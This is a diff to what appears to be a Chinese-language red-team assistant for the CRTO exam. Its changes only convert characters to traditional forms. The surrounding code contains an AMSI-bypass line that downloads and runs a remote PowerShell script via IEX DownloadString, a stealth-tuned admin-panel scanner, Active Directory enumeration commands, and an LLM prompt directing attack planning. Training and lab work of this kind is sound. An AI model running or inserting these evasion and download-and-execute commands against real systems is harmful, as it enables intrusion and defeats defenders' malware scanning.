@@ -1357,12 +1357,12 @@ class CRTORedTeamAssistant:
     def _check_crto_objectives_met(self) -> bool:
         """
         檢查是否已達成 CRTO 考試的目標。
-        這需要根據實際 CRTO 考試的要求進行定制。
+        這需要根據實際 CRTO 考試的要求進行定製。
         """
-        # 這裡需要根據實際 CRTO 考試的要求進行定制。
+        # 這裡需要根據實際 CRTO 考試的要求進行定製。
         # 範例目標：
         # 1. 獲取域管理員權限
-        # 2. 控制至少 X 台機器
+        # 2. 控制至少 X 臺機器
         # 3. 提取 X 個旗標 (例如 sensitive files 中的特定內容)
 
         # 檢查是否已獲取域管理員權限
@@ -1370,10 +1370,10 @@ class CRTORedTeamAssistant:
             self.console.print("[bold green]🎉 CRTO 目標達成: 已獲取域管理員權限！[/bold green]")
             return True
         
-        # 檢查是否控制了至少 X 台機器
-        required_controlled_machines = 2 # 假設需要控制 2 台機器
+        # 檢查是否控制了至少 X 臺機器
+        required_controlled_machines = 2 # 假設需要控制 2 臺機器
         if len(self.attack_state.controlled_hosts) >= required_controlled_machines:
-            self.console.print(f"[bold green]🎉 CRTO 目標達成: 已控制 {len(self.attack_state.controlled_hosts)}/{required_controlled_machines} 台機器！[/bold green]")
+            self.console.print(f"[bold green]🎉 CRTO 目標達成: 已控制 {len(self.attack_state.controlled_hosts)}/{required_controlled_machines} 臺機器！[/bold green]")
             return True
 
         # 檢查是否提取了 X 個旗標
@@ -2028,7 +2028,7 @@ class WebAnalyzer:
             
     def find_admin_panels(self, base_url: str, **kwargs) -> List[Dict[str, Any]]:
         """
-        掃描常見的管理後台路徑。
+        掃描常見的管理後臺路徑。
         """
         # 隱匿參數
         rate_limit = kwargs.get('rate_limit', 20)
@@ -2043,7 +2043,7 @@ class WebAnalyzer:
         ]
         
         found_panels = []
-        self.console.print(f"\n[bold magenta]🔍 開始對 {base_url} 進行後台路徑掃描...[/bold magenta]")
+        self.console.print(f"\n[bold magenta]🔍 開始對 {base_url} 進行後臺路徑掃描...[/bold magenta]")
         self.console.print(f"[dim]   (速率: {rate_limit} req/s, 抖動: {jitter_ms}ms, 超時: {timeout_s}s)[/dim]")
 
         def check_path(path: str):
@@ -2063,7 +2063,7 @@ class WebAnalyzer:
                         'status': response.status_code,
                         'title': self._extract_title(response.text)
                     }
-                    self.console.print(f"[green]✅ 發現潛在後台: {url} (狀態: {result['status']})[/green]")
+                    self.console.print(f"[green]✅ 發現潛在後臺: {url} (狀態: {result['status']})[/green]")
                     return result
             except requests.RequestException:
                 pass
@@ -2076,7 +2076,7 @@ class WebAnalyzer:
                 if result:
                     found_panels.append(result)
                     
-        self.console.print(f"[bold green]⏹️  後台路徑掃描完成。發現 {len(found_panels)} 個潛在後台。[/bold green]")
+        self.console.print(f"[bold green]⏹️  後臺路徑掃描完成。發現 {len(found_panels)} 個潛在後臺。[/bold green]")
         return found_panels
 
     def extract_sensitive_info(self, url: str) -> Dict[str, List[str]]:
@@ -2431,7 +2431,7 @@ class AISuggestionEngine:
             "你是一個經驗豐富的紅隊滲透測試專家，你的任務是分析提供的掃描結果和目標的最新攻擊狀態。"
             "你的首要目標是幫助使用者完成 CRTO 考試目標，包括："
             "1. 獲取域管理員權限 (如果尚未達成)。"
-            "2. 控制至少 2 台主機 (如果尚未達成)。"
+            "2. 控制至少 2 臺主機 (如果尚未達成)。"
             "3. 提取至少 1 個旗標 (例如關鍵設定檔中的敏感資訊)。"
             "基於當前進度，請生成下一步的最佳攻擊建議，並考慮以下優先級："
             "- 如果權限較低，優先考慮權限提升或憑證存取。"
@@ -2950,7 +2950,7 @@ class InternalRecon:
         return self._generate_command_info(
             command='net group "Domain Computers" /domain',
             title="枚舉域電腦",
-            description="了解網路中有哪些主機可以幫助規劃下一步的攻擊路徑。"
+            description="瞭解網路中有哪些主機可以幫助規劃下一步的攻擊路徑。"
         )
 
     def get_local_admins_cmd(self) -> dict:
@@ -2986,7 +2986,7 @@ class InternalRecon:
         return self._generate_command_info(
             command="whoami /priv",
             title="檢查用戶特權",
-            description="了解當前用戶的特權對於判斷權限提升的可能性至關重要。"
+            description="瞭解當前用戶的特權對於判斷權限提升的可能性至關重要。"
         )
     def get_netstat_cmd(self) -> dict:
         """
@@ -3026,10 +3026,10 @@ class Evasion:
     def get_amsi_bypass_powershell(self) -> str:
         """
         返回一個經過驗證的 PowerShell AMSI bypass one-liner。
-        此技術通過在内存中修補 amsi.dll 的 AmsiScanBuffer 函數來實現繞過。
+        此技術通過在內存中修補 amsi.dll 的 AmsiScanBuffer 函數來實現繞過。
         """
-        # 这是一个社區熟知的、經過混淆和編碼的 bypass one-liner
-        # 原始来源: Matt Graeber
+        # 這是一個社區熟知的、經過混淆和編碼的 bypass one-liner
+        # 原始來源: Matt Graeber
         bypass = "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/mattifestation/AMSITrigger/main/AMSITrigger.ps1');"
         bypass += " Find-AmsiScanBuffer"
         
@@ -3126,7 +3126,7 @@ class AttackState:
     def check_crto_objectives_met(self) -> bool:
         """
         檢查是否已達成 CRTO 考試的目標。
-        這需要根據實際 CRTO 考試的要求進行定制。
+        這需要根據實際 CRTO 考試的要求進行定製。
         """
         # 示例: 如果目標是獲取域管理員權限
         if self.crto_objectives["get_domain_admin"]:
@@ -4287,12 +4287,12 @@ class CRTORedTeamAssistant:
     def _check_crto_objectives_met(self) -> bool:
         """
         檢查是否已達成 CRTO 考試的目標。
-        這需要根據實際 CRTO 考試的要求進行定制。
+        這需要根據實際 CRTO 考試的要求進行定製。
         """
-        # 這裡需要根據實際 CRTO 考試的要求進行定制。
+        # 這裡需要根據實際 CRTO 考試的要求進行定製。
         # 範例目標：
         # 1. 獲取域管理員權限
-        # 2. 控制至少 X 台機器
+        # 2. 控制至少 X 臺機器
         # 3. 提取 X 個旗標 (例如 sensitive files 中的特定內容)
 
         # 檢查是否已獲取域管理員權限
@@ -4300,10 +4300,10 @@ class CRTORedTeamAssistant:
             self.console.print("[bold green]🎉 CRTO 目標達成: 已獲取域管理員權限！[/bold green]")
             return True
         
-        # 檢查是否控制了至少 X 台機器
-        required_controlled_machines = 2 # 假設需要控制 2 台機器
+        # 檢查是否控制了至少 X 臺機器
+        required_controlled_machines = 2 # 假設需要控制 2 臺機器
         if len(self.attack_state.controlled_hosts) >= required_controlled_machines:
-            self.console.print(f"[bold green]🎉 CRTO 目標達成: 已控制 {len(self.attack_state.controlled_hosts)}/{required_controlled_machines} 台機器！[/bold green]")
+            self.console.print(f"[bold green]🎉 CRTO 目標達成: 已控制 {len(self.attack_state.controlled_hosts)}/{required_controlled_machines} 臺機器！[/bold green]")
             return True
 
         # 檢查是否提取了 X 個旗標
@@ -4958,7 +4958,7 @@ class WebAnalyzer:
             
     def find_admin_panels(self, base_url: str, **kwargs) -> List[Dict[str, Any]]:
         """
-        掃描常見的管理後台路徑。
+        掃描常見的管理後臺路徑。
         """
         # 隱匿參數
         rate_limit = kwargs.get('rate_limit', 20)
@@ -4973,7 +4973,7 @@ class WebAnalyzer:
         ]
         
         found_panels = []
-        self.console.print(f"\n[bold magenta]🔍 開始對 {base_url} 進行後台路徑掃描...[/bold magenta]")
+        self.console.print(f"\n[bold magenta]🔍 開始對 {base_url} 進行後臺路徑掃描...[/bold magenta]")
         self.console.print(f"[dim]   (速率: {rate_limit} req/s, 抖動: {jitter_ms}ms, 超時: {timeout_s}s)[/dim]")
 
         def check_path(path: str):
@@ -4993,7 +4993,7 @@ class WebAnalyzer:
                         'status': response.status_code,
                         'title': self._extract_title(response.text)
                     }
-                    self.console.print(f"[green]✅ 發現潛在後台: {url} (狀態: {result['status']})[/green]")
+                    self.console.print(f"[green]✅ 發現潛在後臺: {url} (狀態: {result['status']})[/green]")
                     return result
             except requests.RequestException:
                 pass
@@ -5006,7 +5006,7 @@ class WebAnalyzer:
                 if result:
                     found_panels.append(result)
                     
-        self.console.print(f"[bold green]⏹️  後台路徑掃描完成。發現 {len(found_panels)} 個潛在後台。[/bold green]")
+        self.console.print(f"[bold green]⏹️  後臺路徑掃描完成。發現 {len(found_panels)} 個潛在後臺。[/bold green]")
         return found_panels
 
     def extract_sensitive_info(self, url: str) -> Dict[str, List[str]]:
@@ -5361,7 +5361,7 @@ class AISuggestionEngine:
             "你是一個經驗豐富的紅隊滲透測試專家，你的任務是分析提供的掃描結果和目標的最新攻擊狀態。"
             "你的首要目標是幫助使用者完成 CRTO 考試目標，包括："
             "1. 獲取域管理員權限 (如果尚未達成)。"
-            "2. 控制至少 2 台主機 (如果尚未達成)。"
+            "2. 控制至少 2 臺主機 (如果尚未達成)。"
             "3. 提取至少 1 個旗標 (例如關鍵設定檔中的敏感資訊)。"
             "基於當前進度，請生成下一步的最佳攻擊建議，並考慮以下優先級："
             "- 如果權限較低，優先考慮權限提升或憑證存取。"
@@ -5490,7 +5490,7 @@ Format-Table -AutoSize -Wrap
             keywords_ps=keywords_ps,
             drive_path=drive_path_formatted
         )
-        # 將多行 PowerShell 腳本轉換為單行，並確保反斜杠被正確轉義，以便在 powershell.exe -Command 中使用
+        # 將多行 PowerShell 腳本轉換為單行，並確保反斜槓被正確轉義，以便在 powershell.exe -Command 中使用
         powershell_script_oneliner = powershell_script.replace('\n', '; ').replace('`', '``') # 確保 ` 符號被轉義
         # 最終的命令會將整個腳本包裝在 \"\" 內部
         ps_command = f"powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"{powershell_script_oneliner}\""
@@ -5882,7 +5882,7 @@ class InternalRecon:
         return self._generate_command_info(
             command='net group "Domain Computers" /domain',
             title="枚舉域電腦",
-            description="了解網路中有哪些主機可以幫助規劃下一步的攻擊路徑。"
+            description="瞭解網路中有哪些主機可以幫助規劃下一步的攻擊路徑。"
         )
 
     def get_local_admins_cmd(self) -> dict:
@@ -5913,10 +5913,10 @@ class Evasion:
     def get_amsi_bypass_powershell(self) -> str:
         """
         返回一個經過驗證的 PowerShell AMSI bypass one-liner。
-        此技術通過在内存中修補 amsi.dll 的 AmsiScanBuffer 函數來實現繞過。
+        此技術通過在內存中修補 amsi.dll 的 AmsiScanBuffer 函數來實現繞過。
         """
-        # 这是一个社區熟知的、經過混淆和編碼的 bypass one-liner
-        # 原始来源: Matt Graeber
+        # 這是一個社區熟知的、經過混淆和編碼的 bypass one-liner
+        # 原始來源: Matt Graeber
         bypass = "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/mattifestation/AMSITrigger/main/AMSITrigger.ps1');"
         bypass += " Find-AmsiScanBuffer"
         
@@ -6023,7 +6023,7 @@ class AttackState:
     def check_crto_objectives_met(self) -> bool:
         """
         檢查是否已達成 CRTO 考試的目標。
-        這需要根據實際 CRTO 考試的要求進行定制。
+        這需要根據實際 CRTO 考試的要求進行定製。
         """
         # 示例: 如果目標是獲取域管理員權限
         if self.crto_objectives["get_domain_admin"]:
